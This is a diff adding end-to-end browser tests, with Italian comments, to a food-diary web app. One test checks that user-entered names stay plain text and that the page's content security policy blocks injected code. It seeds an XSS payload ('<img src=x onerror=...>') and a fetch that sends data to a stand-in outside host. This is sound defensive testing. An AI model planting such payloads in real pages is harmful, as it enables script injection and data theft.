@@ -401,6 +401,50 @@ const scenarios = {
     await b.page.waitForTimeout(200);
     ok('senza IndexedDB lo dice e nasconde i pulsanti', await b.$('#photos-unavailable').isVisible() && !(await b.$('#photos-body').isVisible()));
   },
+  async sicurezza({ start, ok }) {
+    // Nomi scritti apposta per diventare HTML, come potrebbero arrivare da un backup costruito da altri: ovunque devono restare testo.
+    const EVIL = '<img src=x onerror="window.__bucato=1">';
+    const food = { id: 'mio-1', name: EVIL.slice(0, 40), custom: true, per100g: { kcal: 100, protein: 1, carbs: 1, fat: 1 }, portions: [{ label: '<b>1</b>', grams: 30 }] };
+    const a = await start({ seed: { profile: { ...PROFILE, name: EVIL }, logs: { [dayKey(0)]: day({ lunch: [entry(300, { name: EVIL, foodId: 'mio-1' })] }) }, customFoods: [food],
+      favorites: [{ id: 'f1', name: EVIL, items: [{ foodId: null, name: EVIL, grams: 100, kcal: 100, protein: 1, carbs: 1, fat: 1 }] }], journal: { [dayKey(0)]: { note: EVIL, mood: null } } } });
+    for (const hash of ['#home', '#diary', '#recipes', '#progress', '#settings', '#settings/data']) await a.go(hash);
+    await a.go('#home');
+    await a.$('#add-food-button').click(); await a.page.waitForTimeout(200);
+    await a.page.fill('#food-search', '<img'); await a.page.waitForTimeout(400);
+    ok('i nomi scritti dall\'utente restano testo in ogni pagina', await a.page.evaluate(() => window.__bucato === undefined && document.querySelectorAll('img[src="x"]').length === 0));
+    ok('nessun errore della politica nell\'uso normale', a.errors.length === 0, a.errors.join(' | '));
+    a.errors.length = 0;
+    // E se un giorno uno scappasse: la politica della pagina ferma il codice in linea e gli invii verso altri siti.
+    const blocked = await a.page.evaluate(async () => {
+      const hits = [];
+      document.addEventListener('securitypolicyviolation', event => hits.push(event.effectiveDirective));
+      const box = document.createElement('div');
+      box.innerHTML = '<img src="data:image/gif;base64,R0lGODlhAQABAAAAACwAAAAAAQABAAA=" onload="window.__bucato=1">';
+      document.body.append(box);
+      const sent = await fetch('https://esempio.invalid/?dati=1').then(() => true, () => false);
+      await new Promise(resolve => setTimeout(resolve, 200));
+      box.remove();
+      return { ran: window.__bucato === 1, sent, hits };
+    });
+    ok('codice in linea e connessioni esterne bloccati', !blocked.ran && !blocked.sent && blocked.hits.includes('script-src-attr') && blocked.hits.includes('connect-src'), JSON.stringify(blocked));
+    a.errors.length = 0;                                   // le due violazioni volute finiscono nella console
+  },
+  async finestre({ start, ok }) {
+    // La scheda del browser e l'app installata usano gli stessi dati: ognuna deve vedere ciò che scrive l'altra.
+    const a = await start({ seed: { logs: { [dayKey(0)]: day({ breakfast: [entry(200)] }) } } });
+    const other = await a.ctx.newPage();
+    await other.clock.install({ time: new Date(NOW) });
+    await other.goto(BASE); await other.waitForSelector('#app-section', { state: 'visible' });
+    const water = '#water-dialog [data-water="250"]';
+    const drink = page => page.evaluate(s => document.querySelector(s).click(), water);
+    await drink(a.page); await other.waitForTimeout(150);
+    await drink(other); await other.waitForTimeout(150);
+    const total = Object.values((await a.stored('habits')).water)[0];
+    ok('un bicchiere per finestra: sono due', total === 500, String(total));
+    await a.go('#settings/data');
+    await a.$('#delete-button').click(); await a.$('#delete-confirm').click(); await other.waitForTimeout(300);
+    ok('cancellare tutto in una finestra vale anche nell\'altra, che non riscrive niente', await other.locator('#onboarding-section').isVisible() && (await a.stored('profile')) === null && (await a.stored('logs')) === null);
+  },
 };
 
 (async () => {
